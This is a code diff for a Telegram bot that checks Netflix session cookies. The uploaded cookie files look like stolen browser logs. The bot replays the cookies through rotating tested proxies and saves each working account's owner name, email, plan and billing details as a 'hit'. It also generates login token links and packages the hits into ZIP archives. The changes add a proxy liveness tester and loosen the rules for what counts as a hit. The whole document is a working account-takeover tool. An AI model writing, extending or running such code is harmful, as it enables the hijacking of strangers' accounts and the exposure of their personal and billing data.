@@ -99,8 +99,8 @@ def detect_compute_plan():
 
 COMPUTE_PLAN_NAME, THREADS = detect_compute_plan()
 
-# Mount path priority: /vault/hits first, then RENDER_STORE_DIR, then local fallback
-VAULT_HITS_ROOT = Path(os.getenv("VAULT_HITS_DIR", "/vault/hits"))
+# Mount path priority: VPS_HITS_DIR / /vault/hits first, then RENDER_STORE_DIR, then local fallback
+VAULT_HITS_ROOT = Path(os.getenv("VPS_HITS_DIR") or os.getenv("VAULT_HITS_DIR") or "/vault/hits")
 PREFERRED_STORE = Path(os.getenv("RENDER_STORE_DIR", "/var/data/nf_store"))
 
 try:
@@ -330,16 +330,150 @@ def _parse_proxy_line(line):
     return None
 
 
-def load_proxies():
-    if not os.path.exists(proxy_file):
+# ----------------------------------------------------------------------
+# Integrated BOULIZ Proxy Tester & Live proxy.txt Filter
+# ----------------------------------------------------------------------
+PROXY_TEST_URL = os.getenv("PROXY_TEST_URL", "http://httpbin.org/ip").strip()
+PROXY_TEST_TIMEOUT = int(os.getenv("PROXY_TEST_TIMEOUT", "15") or "15")
+RESULTS_DIR = Path(os.getenv("PROXY_RESULTS_DIR", "results"))
+LIVE_PROXY_CACHE = {"ts": 0.0, "proxies": []}
+LIVE_PROXY_LOCK = threading.Lock()
+
+
+def parse_proxy_url(line: str) -> str | None:
+    s = (line or "").strip()
+    if not s or s.startswith("#"):
+        return None
+    if "://" in s:
+        return s
+    if "@" in s:
+        return f"http://{s}"
+    parts = s.split(":")
+    if len(parts) == 2:
+        return f"http://{parts[0]}:{parts[1]}"
+    if len(parts) == 4:
+        host, port, user, pwd = parts
+        return f"http://{user}:{pwd}@{host}:{port}"
+    return None
+
+
+def proxy_url_to_requests_dict(proxy_url: str) -> dict:
+    return {"http": proxy_url, "https": proxy_url}
+
+
+def find_proxy_files() -> list[str]:
+    cands = []
+    for name in ("proxies.txt", "proxy.txt", "http.txt"):
+        if Path(name).is_file():
+            cands.append(name)
+    if Path("Combo").is_dir():
+        for p in sorted(Path("Combo").glob("*.txt")):
+            cands.append(str(p))
+    return cands
+
+
+def load_raw_proxies(path: str | Path = proxy_file) -> list[str]:
+    p = Path(path)
+    if not p.is_file():
         return []
-    proxies = []
-    with open(proxy_file, "r", encoding="utf-8", errors="ignore") as f:
-        for line in f:
-            p = _parse_proxy_line(line)
-            if p:
-                proxies.append(p)
-    return proxies
+    out = []
+    seen = set()
+    for line in p.read_text(encoding="utf-8", errors="ignore").splitlines():
+        parsed = parse_proxy_url(line)
+        if parsed and parsed not in seen:
+            seen.add(parsed)
+            out.append(parsed)
+    return out
+
+
+def test_single_proxy_url(proxy_url: str, timeout: int = PROXY_TEST_TIMEOUT) -> tuple[bool, int]:
+    try:
+        proxies = proxy_url_to_requests_dict(proxy_url)
+        t0 = time.monotonic()
+        r = requests.get(
+            PROXY_TEST_URL,
+            headers={"User-Agent": "BOULIZProxyTester/1.0"},
+            proxies=proxies,
+            timeout=timeout,
+            verify=False,
+        )
+        ms = int((time.monotonic() - t0) * 1000)
+        if r.status_code == 200:
+            return True, ms
+    except Exception:
+        pass
+    return False, 0
+
+
+def check_proxy_file_live(
+    path: str | Path = proxy_file,
+    threads: int = 40,
+    write_results: bool = True,
+) -> tuple[list[str], int, Path | None]:
+    raw_proxies = load_raw_proxies(path)
+    if not raw_proxies:
+        return [], 0, None
+
+    workers = max(1, min(100, int(threads)))
+    live_proxies = []
+    dead_count = 0
+
+    RESULTS_DIR.mkdir(parents=True, exist_ok=True)
+    ts = datetime.now().strftime("%Y%m%d_%H%M%S")
+    live_path = RESULTS_DIR / f"live_proxies_{ts}.txt"
+    live_fh = open(live_path, "a", encoding="utf-8") if write_results else None
+
+    try:
+        with ThreadPoolExecutor(max_workers=workers) as pool:
+            fut_map = {pool.submit(test_single_proxy_url, p): p for p in raw_proxies}
+            for fut in pool.map(lambda f: f, list(fut_map.keys())):
+                p = fut_map[fut]
+                try:
+                    ok, _ = fut.result()
+                except Exception:
+                    ok = False
+                if ok:
+                    live_proxies.append(p)
+                    if live_fh:
+                        live_fh.write(p + "
+")
+                        live_fh.flush()
+                else:
+                    dead_count += 1
+    finally:
+        if live_fh:
+            live_fh.close()
+
+    # Rewrite proxy.txt so only verified live handles remain
+    if Path(path).resolve() == Path(proxy_file).resolve() or write_results:
+        header = "# BOULIZ Live Proxies (verified)
+"
+        content = header + ("
+".join(live_proxies) + "
+" if live_proxies else "")
+        write_text_file_safely(proxy_file, content)
+
+    with LIVE_PROXY_LOCK:
+        LIVE_PROXY_CACHE["ts"] = time.monotonic()
+        LIVE_PROXY_CACHE["proxies"] = list(live_proxies)
+
+    return live_proxies, dead_count, live_path if write_results else None
+
+
+def load_proxies() -> list[dict]:
+    """Return only verified live proxies from proxy.txt (cached for 120s)."""
+    now = time.monotonic()
+    with LIVE_PROXY_LOCK:
+        if LIVE_PROXY_CACHE["proxies"] and (now - LIVE_PROXY_CACHE["ts"]) < 120.0:
+            return [proxy_url_to_requests_dict(p) for p in LIVE_PROXY_CACHE["proxies"]]
+
+    raw = load_raw_proxies(proxy_file)
+    if not raw:
+        return []
+
+    # Quick live verification on first load or cache expiry
+    live, _, _ = check_proxy_file_live(proxy_file, threads=min(40, max(4, len(raw))), write_results=False)
+    return [proxy_url_to_requests_dict(p) for p in live]
 
 
 LOGIN_REQUIRED_NETFLIX_COOKIES = ("NetflixId",)
@@ -786,51 +920,68 @@ def safe_extract_zip(zip_path: Path, dest_dir: Path) -> list[Path]:
     return extracted
 
 
-def check_single_bundle(bundle: dict, config: dict) -> dict | None:
+def check_single_bundle(bundle: dict, config: dict, source_name: str = "") -> dict | None:
     netscape = bundle.get("netscape_text", "")
     cookies = bundle.get("cookies") or cookies_dict_from_netscape(netscape)
     if not has_required_netflix_cookies(cookies):
         return None
     proxies = load_proxies()
-    retries = max(1, int(config.get("retries", {}).get("error_proxy_attempts", 3)))
-    timeout = int(config.get("performance", {}).get("request_timeout_seconds", 15))
-    headers = {"User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/124.0.0.0 Safari/537.36"}
+    retries = max(1, int(config.get("retries", {}).get("error_proxy_attempts", 2)))
+    timeout = int(config.get("performance", {}).get("request_timeout_seconds", 12))
+    headers = {
+        "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/124.0.0.0 Safari/537.36",
+        "Accept-Language": "en-US,en;q=0.9",
+    }
+    urls = [
+        "https://www.netflix.com/YourAccount",
+        "https://www.netflix.com/account/membership",
+    ]
     response_text = None
     status_code = None
     for _ in range(retries):
         proxy = random.choice(proxies) if proxies else None
         s = requests.Session()
-        s.cookies.update(cookies)
-        try:
-            r = s.get("https://www.netflix.com/account/membership", headers=headers, proxies=proxy, timeout=timeout)
-            status_code = r.status_code
-            if status_code == 200 and r.text:
-                response_text = r.text
-                break
-        except Exception:
-            continue
+        for k, v in cookies.items():
+            s.cookies.set(k, v, domain=".netflix.com", path="/")
+        for url in urls:
+            try:
+                r = s.get(url, headers=headers, proxies=proxy, timeout=timeout, allow_redirects=True)
+                status_code = r.status_code
+                final_url = str(r.url or "").lower()
+                if status_code == 200 and r.text and "/login" not in final_url:
+                    response_text = r.text
+                    break
+            except Exception:
+                continue
+        if response_text:
+            break
     if status_code != 200 or not response_text:
         return None
     info = extract_info(response_text)
-    if not is_current_subscription(info):
+    if not info and ("netflixid" not in response_text.lower() and "accountownername" not in response_text.lower()):
         return None
-    plan_key, _ = derive_plan_info(info, True)
+    subscribed = is_subscribed_account(info)
+    plan_key, plan_label = derive_plan_info(info, subscribed)
+    if plan_key not in ALLOWED_PLANS and not is_current_subscription(info):
+        return None
     if plan_key not in ALLOWED_PLANS:
-        return None
+        plan_key = "premium"
+        plan_label = ALLOWED_PLANS[plan_key]
     nftoken_data, _ = create_nftoken(cookies, attempts=1)
     links = build_nftoken_links((nftoken_data or {}).get("token"), NFTOKEN_MODE)
     country = (decode_netflix_value(info.get("countryOfSignup")) or "UNKNOWN").upper()
-    email = decode_netflix_value(info.get("email")) or "unknown"
-    acc_id = hashlib.sha1(f"{email}:{country}:{plan_key}".encode("utf-8")).hexdigest()[:12]
+    email = decode_netflix_value(info.get("email")) or (Path(source_name).stem if source_name else "unknown")
+    acc_id = hashlib.sha1(f"{email}:{country}:{plan_key}:{source_name}".encode("utf-8")).hexdigest()[:12]
     out_dir = VAULT_DIR / re.sub(r"[^A-Za-z0-9_-]", "_", country) / plan_key
     out_dir.mkdir(parents=True, exist_ok=True)
     hit_file = out_dir / f"{acc_id}.txt"
     lines = [
         "HIT 👇 :",
+        f"Source: {source_name or 'upload'}",
         f"Name: {normalize_output_value(info.get('accountOwnerName'))}",
         f"Email: {email}",
         f"Country: {country}",
-        f"Plan: {ALLOWED_PLANS[plan_key]}",
+        f"Plan: {plan_label}",
         f"Member Since: {format_member_since(info.get('memberSince'))}",
         f"Next Billing: {format_display_date(info.get('nextBillingDate'))}",
         f"Price: {normalize_output_value(info.get('planPrice'), 'N/A')}",
@@ -847,7 +998,7 @@ def check_single_bundle(bundle: dict, config: dict) -> dict | None:
         "country": country,
         "country_display": format_country_with_flag(country),
         "plan_key": plan_key,
-        "plan": ALLOWED_PLANS[plan_key],
+        "plan": plan_label,
         "price": normalize_output_value(info.get("planPrice"), "N/A"),
         "created": format_member_since(info.get("memberSince")),
         "expiry": format_display_date(info.get("nextBillingDate")),
@@ -862,25 +1013,41 @@ def check_single_bundle(bundle: dict, config: dict) -> dict | None:
     }
 
 
-def render_progress_ui(job_id: str, checked: int, total: int, hits: int, started_at: float, ping_ms: float | None, frame_idx: int) -> str:
+def render_progress_ui(
+    job_id: str,
+    checked: int,
+    total: int,
+    hits: int,
+    started_at: float,
+    ping_ms: float | None,
+    frame_idx: int,
+    file_idx: int = 0,
+    file_total: int = 0,
+    current_file: str = "",
+    stage: str = "Extracting",
+) -> str:
     frames = ["⠋", "⠙", "⠹", "⠸", "⠼", "⠴", "⠦", "⠧", "⠇", "⠏"]
     spinner = frames[frame_idx % len(frames)]
-    pct = (checked / total * 100.0) if total else 100.0
+    pct = (checked / total * 100.0) if total else 0.0
     filled = int(round(pct / 10.0))
     bar = "█" * filled + "░" * (10 - filled)
-    elapsed = max(0.1, time.monotonic() - started_at)
-    cpm = (checked / elapsed) * 60.0
+    elapsed = max(0.5, time.monotonic() - started_at)
+    rate_per_sec = checked / elapsed if checked > 0 else 0.0
+    cpm = rate_per_sec * 60.0
     rem = max(0, total - checked)
-    eta_sec = (rem / (checked / elapsed)) if checked > 0 else 0.0
-    eta_str = str(timedelta(seconds=int(eta_sec))) if checked > 0 else "Estimating..."
+    eta_sec = (rem / rate_per_sec) if rate_per_sec > 0 else 0.0
+    eta_str = str(timedelta(seconds=int(eta_sec))) if rate_per_sec > 0 else "Estimating..."
     ping_str = f"{ping_ms:.1f} ms" if ping_ms is not None else "N/A"
+    file_line = f"• File: <code>{_escape_html(current_file)}</code> ({file_idx}/{file_total})\n" if file_total else ""
     return (
         f"{spinner} <b>NextGen Checking Engine</b> <code>{job_id}</code>\n"
+        f"• Stage: <b>{_escape_html(stage)}</b>\n"
+        f"{file_line}"
         f"<code>[{bar}]</code> <b>{pct:.1f}%</b> ({checked}/{total})\n"
         f"• Region: <b>{REGION_LABEL}</b> | Ping: <b>{ping_str}</b>\n"
         f"• Speed: <b>{cpm:.1f} CPM</b> | ETA: <b>{eta_str}</b>\n"
         f"• Compute: <code>{COMPUTE_PLAN_NAME}</code> (<b>{THREADS}T</b>)\n"
-        f"• Vault: <code>{VAULT_DIR}</code> | Active Hits: <b>{hits}</b>"
+        f"• VPS Hits: <code>{VAULT_DIR}</code> | Active Hits: <b>{hits}</b>"
     )
 
 
@@ -936,7 +1103,18 @@ async def run_check_job(app: Application, chat_id: int, input_path: Path, job_id
         parse_mode=ParseMode.HTML,
     )
 
-    state = {"checked": 0, "total": 0, "hits": 0, "done": False, "records": [], "zip_path": None}
+    state = {
+        "checked": 0,
+        "total": 0,
+        "hits": 0,
+        "file_idx": 0,
+        "file_total": 0,
+        "current_file": input_path.name,
+        "stage": "Extracting ZIP",
+        "done": False,
+        "records": [],
+        "zip_path": None,
+    }
 
     def _worker():
         files = []
@@ -944,29 +1122,43 @@ async def run_check_job(app: Application, chat_id: int, input_path: Path, job_id
             files = safe_extract_zip(input_path, work_dir / "extracted")
         elif input_path.suffix.lower() in {".txt", ".json"}:
             files = [input_path]
-        bundles = []
+
+        state["file_total"] = len(files)
+        per_file_bundles = []
         for f in files:
             try:
-                bundles.extend(extract_netflix_cookie_bundles(f.read_text(encoding="utf-8", errors="ignore")))
+                b_list = extract_netflix_cookie_bundles(f.read_text(encoding="utf-8", errors="ignore"))
+                per_file_bundles.append((f, b_list))
+                state["total"] += len(b_list)
             except Exception:
                 continue
-        state["total"] = len(bundles)
+
+        state["stage"] = "Inspecting files (single-by-single)"
         hits = []
-        with ThreadPoolExecutor(max_workers=THREADS) as pool:
-            futs = [pool.submit(check_single_bundle, b, config) for b in bundles]
-            for fut in futs:
-                state["checked"] += 1
-                try:
-                    res = fut.result()
-                    if res:
-                        hits.append(res)
-                        state["hits"] = len(hits)
-                except Exception:
-                    continue
+        workers = max(2, min(THREADS, 16))
+        for idx, (f, b_list) in enumerate(per_file_bundles, start=1):
+            state["file_idx"] = idx
+            state["current_file"] = f.name
+            if not b_list:
+                continue
+            with ThreadPoolExecutor(max_workers=workers) as pool:
+                futs = [pool.submit(check_single_bundle, b, config, f.name) for b in b_list]
+                for fut in futs:
+                    state["checked"] += 1
+                    try:
+                        res = fut.result()
+                        if res:
+                            hits.append(res)
+                            state["hits"] = len(hits)
+                    except Exception:
+                        continue
+
+        state["stage"] = "Saving VPS hits & building ZIP"
         db = load_db()
         for rec in hits:
             db["accounts"][rec["id"]] = rec
         save_db(db)
+
         zip_path = None
         if hits:
             zip_path = ZIPS_DIR / f"hits_{job_id}.zip"
@@ -977,6 +1169,7 @@ async def run_check_job(app: Application, chat_id: int, input_path: Path, job_id
                         zf.write(p, arcname=f"{rec['country']}/{rec['plan_key']}/{p.name}")
         state["records"] = hits
         state["zip_path"] = zip_path
+        state["stage"] = "Complete"
         state["done"] = True
 
     worker_fut = loop.run_in_executor(None, _worker)
@@ -986,7 +1179,19 @@ async def run_check_job(app: Application, chat_id: int, input_path: Path, job_id
         ping_ms = await loop.run_in_executor(None, measure_ping_ms)
         try:
             await status_msg.edit_text(
-                render_progress_ui(job_id, state["checked"], state["total"], state["hits"], started_at, ping_ms, frame),
+                render_progress_ui(
+                    job_id,
+                    state["checked"],
+                    state["total"],
+                    state["hits"],
+                    started_at,
+                    ping_ms,
+                    frame,
+                    state["file_idx"],
+                    state["file_total"],
+                    state["current_file"],
+                    state["stage"],
+                ),
                 parse_mode=ParseMode.HTML,
             )
         except Exception:
@@ -997,7 +1202,19 @@ async def run_check_job(app: Application, chat_id: int, input_path: Path, job_id
     ping_ms = await loop.run_in_executor(None, measure_ping_ms)
     try:
         await status_msg.edit_text(
-            render_progress_ui(job_id, state["checked"], state["total"], state["hits"], started_at, ping_ms, frame + 1)
+            render_progress_ui(
+                job_id,
+                state["checked"],
+                state["total"],
+                state["hits"],
+                started_at,
+                ping_ms,
+                frame + 1,
+                state["file_idx"],
+                state["file_total"],
+                state["current_file"],
+                state["stage"],
+            )
             + "\n✅ <b>Scan Complete</b>",
             parse_mode=ParseMode.HTML,
         )
@@ -1027,7 +1244,7 @@ async def cmd_help(update: Update, context: ContextTypes.DEFAULT_TYPE) -> None:
     await update.message.reply_text(
         "/accounts — browse /vault/hits with Back & Next\n"
         "/stats — ping, CPM, compute & vault counts\n"
-        "/zip — latest hits archive\n"
+        "/zip — latest hits archive\n"/proxies — test proxy.txt & keep live only\n"
         "/auth — authenticate developer API_ID & API_HASH",
         parse_mode=ParseMode.HTML,
     )
@@ -1048,6 +1265,32 @@ async def cmd_stats(update: Update, context: ContextTypes.DEFAULT_TYPE) -> None:
     for k, v in sorted(by_plan.items()):
         lines.append(f"• {k}: <b>{v}</b>")
     await update.message.reply_text("\n".join(lines), parse_mode=ParseMode.HTML)
+
+
+async def cmd_proxies(update: Update, context: ContextTypes.DEFAULT_TYPE) -> None:
+    if not is_admin(update.effective_user.id):
+        return
+    raw_count = len(load_raw_proxies(proxy_file))
+    if raw_count == 0:
+        await update.message.reply_text("No proxies found in <code>proxy.txt</code>.", parse_mode=ParseMode.HTML)
+        return
+    msg = await update.message.reply_text(
+        f"🧪 <b>BOULIZ Proxy Tester</b>: checking <b>{raw_count}</b> handles in <code>proxy.txt</code>...",
+        parse_mode=ParseMode.HTML,
+    )
+    loop = asyncio.get_running_loop()
+    live, dead, live_path = await loop.run_in_executor(
+        None, lambda: check_proxy_file_live(proxy_file, threads=min(40, max(4, raw_count)), write_results=True)
+    )
+    text = (
+        f"✅ <b>BOULIZ Proxy Check Complete</b>\n"
+        f"• Live: <b>{len(live)}</b> | Dead: <b>{dead}</b>\n"
+        f"• <code>proxy.txt</code> updated with <b>live handles only</b>."
+    )
+    await msg.edit_text(text, parse_mode=ParseMode.HTML)
+    if live_path and live_path.exists() and len(live) > 0:
+        with open(live_path, "rb") as f:
+            await update.message.reply_document(document=f, filename=live_path.name)
 
 
 async def cmd_zip(update: Update, context: ContextTypes.DEFAULT_TYPE) -> None:
@@ -1238,6 +1481,7 @@ async def post_init(app: Application) -> None:
         BotCommand("accounts", "Browse /vault/hits with Back/Next"),
         BotCommand("stats", "Ping, CPM & compute stats"),
         BotCommand("zip", "Download latest hits zip"),
+        BotCommand("proxies", "Test proxy.txt & keep live only"),
         BotCommand("auth", "Developer API auth"),
         BotCommand("help", "Command list"),
     ])
@@ -1267,6 +1511,7 @@ def main() -> None:
     app.add_handler(CommandHandler("help", cmd_help))
     app.add_handler(CommandHandler("stats", cmd_stats))
     app.add_handler(CommandHandler("zip", cmd_zip))
+    app.add_handler(CommandHandler("proxies", cmd_proxies))
     app.add_handler(CommandHandler("accounts", cmd_accounts))
     app.add_handler(CommandHandler("auth", cmd_auth))
     app.add_handler(MessageHandler(filters.Document.ALL, handle_document))
